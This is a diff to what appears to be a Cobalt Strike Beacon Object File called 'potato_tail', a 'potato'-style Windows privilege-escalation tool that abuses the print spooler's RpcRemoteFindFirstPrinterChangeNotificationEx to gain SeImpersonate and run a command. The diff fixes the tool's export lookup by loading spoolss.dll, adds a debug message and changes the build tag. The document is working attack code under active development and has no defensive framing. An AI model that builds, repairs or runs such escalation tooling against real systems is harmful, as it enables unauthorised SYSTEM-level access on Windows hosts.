@@ -390,6 +390,17 @@ static BOOL TriggerSeImpersonate(int mode)
         typedef DWORD (WINAPI *pRpcRemote)(HANDLE, DWORD, DWORD, LPWSTR, DWORD, LPWSTR);
         pOpenPrinterA pOpen = (pOpenPrinterA)KERNEL32$GetProcAddress(hSpool, "OpenPrinterA");
         pRpcRemote   pRpc  = (pRpcRemote)KERNEL32$GetProcAddress(hSpool, "RpcRemoteFindFirstPrinterChangeNotificationEx");
+        /* RpcRemoteFindFirstPrinterChangeNotificationEx 在多数系统上由 spoolss.dll 导出，
+           winspool.drv 里没有（实测 "spooler: exports not found"）。两个都找一遍。 */
+        if (!pRpc) {
+            HMODULE hSpoolss = KERNEL32$LoadLibraryA("spoolss.dll");
+            if (hSpoolss)
+                pRpc = (pRpcRemote)KERNEL32$GetProcAddress(hSpoolss, "RpcRemoteFindFirstPrinterChangeNotificationEx");
+        }
+        if (!pRpc) {
+            HMODULE hSpoolss2 = KERNEL32$LoadLibraryA("spoolss.dll");
+            BeaconPrintf(CALLBACK_OUTPUT, "spooler: RpcRemoteFindFirstPrinterChangeNotificationEx not found (winspool.drv, spoolss.dll=%p)\n", (void*)hSpoolss2);
+        }
         if (!pOpen || !pRpc) {
             BeaconPrintf(CALLBACK_ERROR, "spooler: exports not found\n");
             return FALSE;
@@ -458,7 +469,7 @@ void go(char* args, int len)
     char* cmdW = BeaconDataExtract(&parser, &cmdLen);   // UTF-16 命令行
     wchar_t* cmd = (wchar_t*)cmdW;
 
-    BeaconPrintf(CALLBACK_OUTPUT, "potato_tail: mode=%d admin=%d build=%s\n", mode, BeaconIsAdmin(), "efs-paths");
+    BeaconPrintf(CALLBACK_OUTPUT, "potato_tail: mode=%d admin=%d build=%s\n", mode, BeaconIsAdmin(), "spooler-fix");
 
     BuildPipeName();
     BeaconPrintf(CALLBACK_OUTPUT, "pipe: %s\n", g_pipeName);
